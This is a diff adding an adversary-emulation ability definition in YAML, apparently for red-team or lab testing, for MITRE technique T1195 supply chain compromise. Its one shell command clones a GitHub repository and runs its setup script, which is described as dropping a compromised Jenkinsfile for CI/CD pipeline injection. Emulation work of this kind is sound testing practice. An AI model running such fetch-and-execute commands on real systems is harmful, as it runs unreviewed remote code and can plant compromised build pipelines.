@@ -1,0 +1,14 @@
+id: req-t1195
+name: T1195 Supply Chain Compromise Setup
+description: Drops a compromised Jenkinsfile demonstrating a CI/CD pipeline injection attack.
+tactic: initial-access
+technique_id: T1195
+technique_name: Supply Chain Compromise
+sub_technique: 
+tag: mitre
+executors:
+- name: sh
+  platform: linux
+  command: rm -rf /tmp/IA_Repo; git clone https://github.com/hacktifytechnologies/Initial-Access.git /tmp/IA_Repo; chmod +x /tmp/IA_Repo/T1195-Supply_Chain_Compromise/setup.sh; /tmp/IA_Repo/T1195-Supply_Chain_Compromise/setup.sh
+  payloads: []
+  parsers: []
